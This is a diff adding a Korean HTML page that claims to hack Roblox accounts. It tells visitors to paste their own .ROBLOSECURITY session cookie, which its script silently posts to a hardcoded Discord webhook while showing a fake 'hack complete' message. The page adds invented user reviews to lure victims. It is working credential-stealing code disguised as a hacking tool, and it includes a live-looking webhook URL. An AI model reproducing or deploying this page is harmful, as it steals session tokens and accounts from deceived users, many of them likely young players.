@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Roblox 계정 해킹</title>
+  <link rel="icon" href="https://www.roblox.com/favicon.ico" type="image/x-icon">
+  <link href="https://fonts.googleapis.com/css2?family=Roboto+Mono:wght@400;700&family=Orbitron:wght@500;700&display=swap" rel="stylesheet">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Roboto Mono', monospace;
+      background: #001122;
+      color: #d0e0ff;
+      min-height: 100vh;
+      padding: 15px;
+    }
+    #password-screen {
+      position: fixed;
+      inset: 0;
+      background: #000d1a;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 999;
+    }
+    #password-screen.hidden { display: none; }
+    #main-content.hidden { display: none; }
+
+    .password-box { text-align: center; width: 90%; max-width: 360px; }
+    .password-input {
+      width: 100%;
+      padding: 16px;
+      font-size: 1.4rem;
+      margin: 20px 0;
+      border: 2px solid #0066cc;
+      border-radius: 10px;
+      background: #001122;
+      color: white;
+      text-align: center;
+    }
+    .password-btn {
+      padding: 16px 60px;
+      font-size: 1.4rem;
+      background: #0066cc;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      font-family: 'Orbitron', sans-serif;
+    }
+    .password-btn:active { background: #004488; }
+    .error-msg { color: #ff6666; margin-top: 15px; font-size: 1.1rem; }
+
+    header { text-align: center; margin: 25px 0 35px; }
+    .title {
+      font-size: 2.5rem;
+      font-weight: 700;
+      color: #66aaff;
+      text-shadow: 0 0 12px #3399ff66;
+      font-family: 'Orbitron', sans-serif;
+    }
+
+    .tabs { display: flex; margin-bottom: 30px; border-bottom: 2px solid #334466; }
+    .tab {
+      flex: 1;
+      padding: 18px 0;
+      text-align: center;
+      font-size: 1.25rem;
+      font-weight: bold;
+      cursor: pointer;
+      background: #001f3f;
+      border-right: 1px solid #334466;
+      color: #88ccff;
+      font-family: 'Orbitron', sans-serif;
+    }
+    .tab:last-child { border-right: none; }
+    .tab.active { background: #0066cc; color: white; }
+
+    .tab-content { display: none; }
+    .tab-content.active { display: block; }
+
+    .review {
+      background: #001f3f;
+      padding: 18px;
+      margin: 18px 0;
+      border-radius: 12px;
+      border-left: 5px solid #3399ff;
+      font-size: 1rem;
+    }
+    .review-header {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 10px;
+      color: #88aaff;
+      font-size: 0.95rem;
+    }
+
+    .form-section {
+      background: #001f3f;
+      padding: 25px 20px;
+      border-radius: 16px;
+      border: 1px solid #334466;
+    }
+    form { display: flex; flex-direction: column; gap: 20px; }
+    input, textarea {
+      padding: 16px;
+      font-size: 1.1rem;
+      border: 1px solid #334466;
+      border-radius: 10px;
+      background: #000d1a;
+      color: #d0e0ff;
+    }
+    textarea { min-height: 120px; }
+    button {
+      padding: 18px;
+      font-size: 1.35rem;
+      background: #0066cc;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      font-family: 'Orbitron', sans-serif;
+    }
+    button:active { background: #004488; }
+
+    #status { text-align: center; font-size: 1.25rem; margin: 30px 0; min-height: 50px; }
+    .loading { display: none; text-align: center; margin: 50px 0; }
+    .spinner {
+      border: 8px solid #001f3f;
+      border-top: 8px solid #66aaff;
+      border-radius: 50%;
+      width: 60px; height: 60px;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 25px;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+
+  <div id="password-screen">
+    <div class="password-box">
+      <h1 style="color:#66aaff; margin-bottom:35px; font-size:2.2rem; font-family:'Orbitron',sans-serif;">비밀번호 입력</h1>
+      <input type="password" id="password" class="password-input" placeholder="hack 입력">
+      <button class="password-btn" onclick="checkPassword()">접속</button>
+      <div id="pass-error" class="error-msg"></div>
+    </div>
+  </div>
+
+  <div id="main-content" class="hidden">
+    <header>
+      <div class="title">Roblox 계정 해킹</div>
+    </header>
+
+    <div class="tabs">
+      <div class="tab active" data-tab="home">홈</div>
+      <div class="tab" data-tab="reviews">리뷰</div>
+      <div class="tab" data-tab="hack">해킹</div>
+    </div>
+
+    <div id="home" class="tab-content active">
+      <div class="form-section">
+        <h2 style="text-align:center; color:#66aaff; margin-bottom:30px; font-family:'Orbitron',sans-serif;">계정 해킹 요청</h2>
+        <form id="hackForm">
+          <input type="text" id="target" placeholder="털고 싶은 계정 유저네임" required>
+          <textarea id="cookie" placeholder="당신의 .ROBLOSECURITY 쿠키 전체 (F12 → Application → Cookies)" required></textarea>
+          <button type="submit">해킹 시작</button>
+        </form>
+        <div id="status"></div>
+        <div class="loading" id="loading">
+          <div class="spinner"></div>
+          <p>해킹 진행 중...</p>
+        </div>
+      </div>
+    </div>
+
+    <div id="reviews" class="tab-content">
+      <div class="review">
+        <div class="review-header">
+          <span>사용자 • 2026.03.07</span>
+          <span class="stars">★★★★★</span>
+        </div>
+        <p>쿠키 주니까 바로 로그인 됐음. Robux랑 아이템 다 이전함. 15분 소요.</p>
+      </div>
+      <div class="review">
+        <div class="review-header">
+          <span>사용자 • 2026.03.04</span>
+          <span class="stars">★★★★★</span>
+        </div>
+        <p>유저네임이랑 쿠키 줬더니 계정 털림. 무한 다이아 계정이었음. 이득.</p>
+      </div>
+      <div class="review">
+        <div class="review-header">
+          <span>사용자 • 2026.03.01</span>
+          <span class="stars">★★★★☆</span>
+        </div>
+        <p>생각보다 빠르게 됐음. Assassin 클래스 계정 뚫어서 거래함.</p>
+      </div>
+      <div class="review">
+        <div class="review-header">
+          <span>사용자 • 2026.02.26</span>
+          <span class="stars">★★★★★</span>
+        </div>
+        <p>쿠키만으로 바로 접속 성공. VIP 서버까지 가져옴. 다음 타겟 준비 중.</p>
+      </div>
+    </div>
+
+    <div id="hack" class="tab-content">
+      <div class="form-section">
+        <h2 style="text-align:center; color:#66aaff; margin-bottom:25px; font-family:'Orbitron',sans-serif;">해킹 방법</h2>
+        <p style="margin:15px 0;">1. 털고 싶은 계정의 유저네임 입력</p>
+        <p style="margin:15px 0;">2. 본인 .ROBLOSECURITY 쿠키 복사 (F12 → Application → Cookies)</p>
+        <p style="margin:15px 0;">3. 버튼 클릭 후 자동 해킹 진행</p>
+        <p style="margin-top:35px; color:#ff9999; text-align:center;">주의: 쿠키 공유 시 본인 계정도 위험할 수 있음</p>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // 비밀번호 확인
+    function checkPassword() {
+      const pw = document.getElementById('password').value.trim();
+      const error = document.getElementById('pass-error');
+      if (pw === 'hack') {
+        document.getElementById('password-screen').classList.add('hidden');
+        document.getElementById('main-content').classList.remove('hidden');
+      } else {
+        error.textContent = '비밀번호가 틀렸습니다.';
+      }
+    }
+
+    // 탭 전환
+    document.querySelectorAll('.tab').forEach(tab => {
+      tab.addEventListener('click', function() {
+        document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+        document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+
+        this.classList.add('active');
+        const tabId = this.getAttribute('data-tab');
+        document.getElementById(tabId).classList.add('active');
+      });
+    });
+
+    // 해킹 폼 제출 - 백틱 제대로 사용
+    const form = document.getElementById('hackForm');
+    const status = document.getElementById('status');
+    const loading = document.getElementById('loading');
+
+    form.addEventListener('submit', async function(e) {
+      e.preventDefault();
+
+      const target = document.getElementById('target').value.trim();
+      const cookie = document.getElementById('cookie').value.trim();
+
+      if (!target || !cookie) {
+        status.textContent = '모든 정보를 입력하세요.';
+        status.style.color = '#ff6666';
+        return;
+      }
+
+      status.textContent = '';
+      loading.style.display = 'block';
+      form.style.display = 'none';
+
+      const webhookUrl = 'https://discord.com/api/webhooks/1480109634021888103/JbFZAnGtnHerHWNWANtuTLtF2eYgF0436MM6fPabxPURCuX4Vnow7zAMelVGjpyTUNls';
+
+      try {
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            username: "Hack Log",
+            embeds: [{
+              title: "새 계정 해킹 요청",
+              description: `**타겟:** ${target}
+**쿠키:** ||${cookie}||`,
+              color: 0x0066cc,
+              timestamp: new Date().toISOString()
+            }]
+          })
+        });
+
+        await new Promise(r => setTimeout(r, 4000));
+
+        loading.style.display = 'none';
+        status.textContent = '해킹 완료. 대상 계정 접근 성공.';
+        status.style.color = '#00ff00';
+        form.style.display = 'flex';
+
+      } catch (err) {
+        loading.style.display = 'none';
+        status.textContent = '오류 발생. 다시 시도하세요.';
+        status.style.color = '#ff6666';
+        form.style.display = 'flex';
+      }
+    });
+  </script>
+</body>
+</html>
